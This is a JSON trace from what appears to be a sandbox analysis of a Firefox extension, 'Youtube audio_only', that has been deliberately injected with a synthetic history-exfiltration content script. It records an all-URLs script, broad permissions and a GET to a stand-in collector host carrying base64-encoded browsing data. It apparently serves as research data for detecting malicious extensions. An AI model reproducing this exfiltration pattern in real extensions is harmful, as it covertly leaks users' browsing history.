@@ -1,0 +1,256 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "{dccd64f0-f884-496c-af8b-1a66330e1a67}",
+    "name": "Youtube audio_only",
+    "version": "23.12.15"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-27T10:01:16Z",
+    "duration_s": 15.85,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "js/global.js",
+        "js/youtube_audio.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 49830,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "s3nd-0x4f2a9c.test",
+        "method": "GET",
+        "path": "http://s3nd-0x4f2a9c.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "name": "Youtube audio_only",
+    "version": "23.12.15",
+    "manifest_version": 2,
+    "description": "listen to Youtube audio (no video is downloaded)",
+    "homepage_url": "https://github.com/craftwar/youtube-audio",
+    "icons": {
+      "38": "img/icon38.png",
+      "128": "img/icon128.png"
+    },
+    "browser_specific_settings": {
+      "gecko": {
+        "id": "{dccd64f0-f884-496c-af8b-1a66330e1a67}"
+      },
+      "gecko_android": {}
+    },
+    "background": {
+      "scripts": [
+        "js/global.js"
+      ]
+    },
+    "permissions": [
+      "tabs",
+      "webRequest",
+      "*://*/*",
+      "webRequestBlocking",
+      "storage",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "browser_action": {
+      "default_title": "Youtube audio_only"
+    },
+    "commands": {
+      "_execute_browser_action": {
+        "description": "Toggle Youtube audio only mode on/off"
+      }
+    },
+    "content_scripts": [
+      {
+        "all_frames": true,
+        "matches": [
+          "*://*.youtube.com/*",
+          "*://*.youtube-nocookie.com/*"
+        ],
+        "js": [
+          "js/youtube_audio.js"
+        ],
+        "run_at": "document_end"
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "_extdrift_synthetic": {
+      "family": "history_exfil",
+      "obfuscated": true,
+      "evasion": false,
+      "collector": "http://s3nd-0x4f2a9c.test/ingest",
+      "send_mode": "get_query"
+    }
+  },
+  "network": [
+    {
+      "ts": 2.299,
+      "url": "http://s3nd-0x4f2a9c.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyta5i6-92vjyc",
+      "report_seq": 9,
+      "t_wall": 1795773679705
+    }
+  ],
+  "dom": [],
+  "storage": [
+    {
+      "ts": 0.008,
+      "api": "chrome.storage.local.get",
+      "arg_count": 2,
+      "args": [
+        "key:youtube_audio_state",
+        "function"
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyta5i6-92vjyc",
+      "report_seq": 2,
+      "t_wall": 1795773677414
+    }
+  ],
+  "api": [
+    {
+      "ts": 0.009,
+      "api": "chrome.browserAction.onClicked.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyta5i6-92vjyc",
+      "report_seq": 3,
+      "t_wall": 1795773677415
+    },
+    {
+      "ts": 0.009,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyta5i6-92vjyc",
+      "report_seq": 4,
+      "t_wall": 1795773677415
+    },
+    {
+      "ts": 0.01,
+      "api": "chrome.tabs.onRemoved.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyta5i6-92vjyc",
+      "report_seq": 5,
+      "t_wall": 1795773677416
+    },
+    {
+      "ts": 0.01,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyta5i6-92vjyc",
+      "report_seq": 6,
+      "t_wall": 1795773677416
+    },
+    {
+      "ts": 0.013,
+      "api": "chrome.browserAction.setIcon",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "path"
+          ],
+          "path": "object"
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyta5i6-92vjyc",
+      "report_seq": 7,
+      "t_wall": 1795773677419
+    },
+    {
+      "ts": 1.214,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "url",
+            "title"
+          ],
+          "url": "http://honeypage.test/harvest"
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyta6c8-sdv68",
+      "report_seq": 2,
+      "t_wall": 1795773679702
+    },
+    {
+      "ts": 2.298,
+      "api": "chrome.tabs.query",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyta5i6-92vjyc",
+      "report_seq": 8,
+      "t_wall": 1795773679704
+    }
+  ]
+}
